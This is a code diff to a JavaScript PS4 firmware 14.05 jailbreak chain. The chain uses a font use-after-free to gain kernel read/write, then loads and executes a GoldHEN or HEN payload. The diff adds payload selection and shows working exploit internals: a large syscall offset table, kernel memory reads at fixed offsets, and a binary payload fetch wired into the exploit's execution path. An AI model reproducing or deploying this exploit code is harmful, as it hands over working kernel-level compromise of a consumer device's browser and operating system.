@@ -1,4 +1,4 @@
-/* chain_1405.js -- PS4 14.05: font UAF -> kernel R/W -> GoldHEN 14.05 (b19.2).
+/* chain_1405.js -- PS4 14.05: font UAF -> kernel R/W -> GoldHEN (b19.2) or HEN.
 
    Ported natively for GamerReady from "Kex by scamsploited made by BelgiumModz"
    (original host: https://kex-scamsploited.netlify.app/), via the public
@@ -8,15 +8,22 @@
 
    The chain is fully self-contained (own userland UAF, own kernel stage, own
    payload loader), so like chain_psfree.js it runs instead of the jb.js
-   chain: hand-off from js/jb.js at the !off bail. GoldHEN only -- the
-   original package ships no HEN payload.
+   chain: hand-off from js/jb.js at the !off bail. Since cache rev 17 both
+   payloads run here, chosen by ?payload=hen (index.html's HEN button):
+   GoldHEN (bin/goldhen.bin, b19.2) or HEN (bin/hen_1405.bin, ps4-hen
+   pre-release-main-190, the "Add 14.05 support" build). The injection
+   itself is payload-agnostic (the original package shipped GoldHEN only).
+   Note: HEN may restart SceShellUI right after launch -- normal for HEN
+   on PS4 -- so the page can die right after the OK webhook; GoldHEN
+   does not do this.
 
    Port changes (chain logic otherwise verbatim):
    - plog() rewired to this host's #out/#state log and success/fail screens;
    - auto-run on load (this host has no ROOT button); the chain's own
      sessionStorage "x1408s_try" retry-reload (up to 5 attempts) is kept;
    - asset paths are host-relative: fonts/f1405.ttf, js/rpc_worker_1405.js,
-     bin/goldhen_1405.bin (the original used root-absolute paths);
+     bin/goldhen.bin or bin/hen_1405.bin (the original used root-absolute
+     paths);
    - the /result sendBeacon and the original page chrome are not ported;
    - the vendored code runs inside try/catch with a pre-armed watchdog, so
      an unsupported browser gets a fail screen instead of a dead spinner;
@@ -56,6 +63,10 @@
   var TERM = { done: false };
   var LOAD_ERR = false;
   var HAS_WH = typeof window.__grSendWebhook === "function";
+  var PAYLOAD_KIND = (params.get("payload") === "hen"
+    || window.selectedPayload === "hen") ? "hen" : "goldhen";
+  var PAYLOAD_URL = PAYLOAD_KIND === "hen" ? "bin/hen_1405.bin" : "bin/goldhen.bin";
+  window.__gr1405Payload = PAYLOAD_KIND;
   var lastActivity = Date.now();
 
   /* Send the log tail to the opt-in Discord webhook (load.html sets
@@ -152,7 +163,7 @@
   }
 
   /* The chain reports progress through plog(tag, detail). Terminal tags:
-     X1408S-DONE  -> GoldHEN launched, show the success screen;
+     X1408S-DONE  -> GoldHEN/HEN launched (per payload), show the success screen;
      X1408S-RETRY -> the chain reloads itself for a fresh attempt; if the
                      reload does not happen (attempts exhausted) fail in 15s;
      X1408S-NOWIN -> give up. Other ERR-ish tags are logged but not terminal:
@@ -169,7 +180,7 @@
     lastActivity = Date.now();
     if (tag === "X1408S-DONE") {
       TERM.done = true;
-      state("GoldHEN launched");
+      state(PAYLOAD_KIND === "hen" ? "HEN launched" : "GoldHEN launched");
       finish(true);
       return;
     }
@@ -572,7 +583,7 @@ function run(){
             plog("X1408S-API","bigLen="+big.byteLength+" base=0x"+RW.base.toString(16));
             plog("X1408S-TEST","hew="+t1+" refc="+t2+" mod="+sigHex+" hew2="+t4+" mod2="+sig2Hex);
             window.RW=RW; window.RW_READY=true;
-            try{ var gx=new XMLHttpRequest(); gx.open("GET","bin/goldhen_1405.bin?v="+Date.now(),false); gx.overrideMimeType("text/plain; charset=x-user-defined"); gx.send(null); var gt=gx.responseText; var gb=new Uint8Array(gt.length); for(var gi=0;gi<gt.length;gi++) gb[gi]=gt.charCodeAt(gi)&0xff; window.__GOLDBIN=gb; plog("X1408S-GOLDFETCH","len="+gb.length+" h="+Array.prototype.slice.call(gb,0,8).join(",")); }catch(e){ window.__GOLDBIN=null; plog("X1408S-GOLDFETCHERR",String(e)); }
+            try{ var gx=new XMLHttpRequest(); gx.open("GET",PAYLOAD_URL+"?v="+Date.now(),false); gx.overrideMimeType("text/plain; charset=x-user-defined"); gx.send(null); var gt=gx.responseText; var gb=new Uint8Array(gt.length); for(var gi=0;gi<gt.length;gi++) gb[gi]=gt.charCodeAt(gi)&0xff; window.__GOLDBIN=gb; plog("X1408S-GOLDFETCH","kind="+PAYLOAD_KIND+" len="+gb.length+" h="+Array.prototype.slice.call(gb,0,8).join(",")); }catch(e){ window.__GOLDBIN=null; plog("X1408S-GOLDFETCHERR",String(e)); }
             var SYSOFF={1:432,2:2240,3:2176,4:-32,5:128,6:7472,7:4768,10:1952,12:-1984,15:4480,20:4736,23:-512,24:7408,25:-1056,27:7824,28:5952,29:2640,30:4320,31:6576,32:368,33:-704,34:1888,35:1536,36:3648,37:6080,39:-416,41:720,42:288,43:-960,44:3200,47:-800,49:5616,50:2336,53:192,54:5888,55:4256,56:1664,59:816,65:7024,73:-1952,74:0,75:1408,78:4128,79:5216,80:-1824,83:688,86:3232,89:560,90:3984,92:-672,93:5184,95:4832,96:256,97:5984,98:-768,99:5312,100:-864,101:3264,102:-1728,104:6800,105:-1120,106:7056,113:6176,114:-480,116:-896,117:-256,118:-1536,120:3456,121:2736,122:3392,124:2992,125:-1888,126:4576,127:4160,128:2144,131:3424,133:4960,134:3360,135:2448,136:2208,137:2576,138:6928,140:2896,141:1696,147:2928,165:5856,182:1760,183:592,188:1376,189:1792,190:-448,191:7568,192:7376,194:4512,195:3328,196:7792,202:1632,203:7600,204:1248,206:1600,209:5120,232:1216,233:-64,234:3616,235:2512,236:-1344,237:7984,238:-128,239:7184,240:7120,251:953,253:6768,272:2960,289:1344,290:2048,310:-224,315:656,324:7088,325:7856,327:-576,328:4352,329:6736,330:4032,331:3520,332:784,333:7696,334:6704,340:-736,341:4608,343:5392,345:6864,346:3920,362:6144,363:2608,379:1152,392:7280,393:-320,397:-96,400:7728,401:-288,402:624,403:3712,404:5088,405:2672,406:7152,407:3136,408:2864,416:7216,417:3168,421:3060,422:4896,423:-1088,429:5552,430:-1664,431:848,432:-992,433:6608,434:3856,435:7440,441:-1920,442:-1856,443:-608,444:-192,454:464,455:336,456:3296,464:3552,466:4992,475:1728,476:3024,477:6208,478:5584,479:4928,480:2480,481:3776,482:752,483:1824,486:-160,487:400,488:1056,499:496,522:4640,532:7344,533:7888,534:-1600,535:5424,536:5680,538:-1216,539:-1024,540:5648,541:224,542:-384,543:2272,544:1472,545:4416,546:5152,547:6512,548:32,549:6480,550:-1696,551:4544,552:2384,553:2304,554:160,555:-1440,556:-1312,557:6960,558:1184,559:3584,560:5280,563:-1472,564:3952,565:4864,566:2080,567:4224,572:6832,585:880,586:1920,587:4800,588:-1376,591:-1632,592:6448,593:1440,594:-544,595:1024,596:-1184,598:6112,599:-1280,600:1088,601:3104,602:1504,603:3488,604:1568,605:2832,606:5344,607:5456,608:1120,610:1984,611:4192,612:-1152,613:7536,615:3680,616:2768,617:4384,618:6544,619:6016,620:-1248,622:-1504,623:-1568,624:1312,625:4064,626:7312,627:528,628:96,629:2416,630:7632,632:6048,633:8016,634:6672,635:2544,636:-640,637:912,638:4448,639:6640,640:4288,641:6896,642:4096,643:-1760,646:4672,647:6416,648:-928,649:7664,652:5024,653:3888,654:-1408,655:2016,656:-832,657:7920,658:5488,659:5248,660:3744,661:4704,662:5056,663:2800,664:7760,665:7952,666:7248,667:7504,668:2112,669:1280,670:64,671:5520,672:2704,673:1856,674:-1792,675:-352,676:5920,677:6992};
             var mp=RW.read64(bse+0x3cf58b8n);
             var SCR=hit.acc+0x60n;
@@ -1884,10 +1895,10 @@ function run(){
                                      the success path returns without ever logging it, so a successful
                                      GoldHEN launch used to end in a silent spinner (and, on this host,
                                      a false "Failed" 120s later). The payload-exec chain
-                                     (pgR -> p29r -> mr) completing is the real "GoldHEN launched"
+                                     (pgR -> p29r -> mr) completing is the real "payload launched"
                                      signal: mr is only assigned when every gate above passed and
                                      the final exec stub ran. */
-                                  if(typeof mr!=="undefined"){ plog("X1408S-DONE","ok"); }
+                                  if(typeof mr!=="undefined"){ plog("X1408S-DONE","ok payload="+PAYLOAD_KIND); }
                                   else { plog("X1408S-NOWIN","payload exec did not complete (mr unset)"); }
                                   ;
                                   ;
